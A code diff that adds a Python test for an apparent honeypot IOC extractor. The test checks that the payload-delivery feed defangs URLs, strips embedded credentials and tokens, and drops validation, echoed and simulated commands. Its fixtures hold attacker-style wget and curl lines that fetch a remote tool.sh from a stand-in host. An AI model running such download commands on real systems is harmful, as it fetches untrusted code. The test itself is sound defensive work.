@@ -57,3 +57,47 @@ def test_native_docker_deployment_fields_and_validation_flag(tmp_path):
     extract(TARGET, tmp_path, state)
     assert set(state["ips"]) == {"45.142.212.20", "45.142.212.21"}
     assert all(row["high_confidence"] for row in state["ips"].values())
+
+
+def test_payload_delivery_outcomes_hygiene_and_sessions(tmp_path):
+    from datetime import timedelta
+
+    from scripts.extract_iocs import window_rows
+
+    def event(day, session, eventid, **fields):
+        return dict(src_ip="45.142.212.19", timestamp=f"{day}T01:00:00Z",
+                    session=session, eventid=f"cowrie.{eventid}", **fields)
+
+    first = TARGET - timedelta(days=1)
+    emit(tmp_path, "cowrie-hybrid", first, [
+        event(first, "a", "command.input",
+              input="wget https://user:pass@EXAMPLE.NET:443/tool.sh?token=secret#fragment"),
+        event(first, "a", "session.file_download.failed", url="https://example.net/tool.sh"),
+        event(first, "validation", "command.input", input="wget https://example.net/validation"),
+        event(first, "validation", "command.input", input="touch DASHBOARD_VALIDATION_test.bin"),
+        event(first, "a", "command.hybrid", provenance="llm_simulated", input="wget https://example.net/simulated"),
+        event(first, "a", "command.input", input="echo wget https://example.net/echoed"),
+    ])
+    emit(tmp_path, "cowrie-hybrid", TARGET, [
+        event(TARGET, "a", "session.file_download", url="https://example.net/tool.sh", shasum="e" * 64),
+        event(TARGET, "b", "command.input", input="curl https://example.net/tool.sh"),
+        event(TARGET, "b", "session.file_download", url="https://example.net/part.sh", shasum="f" * 64,
+              truncated=True),
+        event(TARGET, "b", "command.input", input="curl http://127.0.0.1/local"),
+    ])
+    state = empty_state()
+    extract(first, tmp_path, state)
+    extract(TARGET, tmp_path, state)
+    export(state, TARGET, tmp_path / "feeds")
+    output = (tmp_path / "feeds/payload-delivery-7d.json").read_text()
+    payload = json.loads(output)
+    assert all(value not in output for value in ("secret", "pass", "fragment", "validation", "simulated", "echoed"))
+    assert "sessions" not in output
+    assert payload["count"] == 2
+    by_url = {row["url_defanged"]: row for row in payload["items"]}
+    item = by_url["hxxps://example[.]net/tool.sh"]
+    assert item["outcomes"] == ["attempted", "captured"]
+    assert item["session_count"] == 2
+    assert item["sha256"] == ["e" * 64]
+    assert by_url["hxxps://example[.]net/part.sh"]["sha256"] == []
+    assert not window_rows(state, TARGET + timedelta(days=7), "payload_delivery", 7)
